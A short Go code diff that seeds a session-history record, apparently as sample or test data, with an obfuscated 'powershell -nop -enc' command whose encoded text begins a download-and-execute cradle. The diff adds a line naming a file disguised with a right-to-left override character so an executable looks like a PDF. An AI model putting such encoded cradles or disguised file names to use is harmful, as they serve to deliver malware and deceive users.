@@ -147,7 +147,7 @@ func main() {
 		panic(err)
 	}
 	if err := s.AddText(hist.ID, "full text", false, "Get-ChildItem C:\\Users\\Public\ncd C:\\Users\\Public\n"+
-		"powershell -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA\nexit\n"); err != nil {
+		"powershell -nop -enc SQBFAFgAIAAoAE4AZQB3AC0ATwBiAGoAZQBjAHQAIABOAGUAdAAuAFcAZQBiAEMAbABpAGUAbgB0ACkA\nWrite-Host 'saved as invoice\u202efdp.exe'\nexit\n"); err != nil {
 		panic(err)
 	}
 }
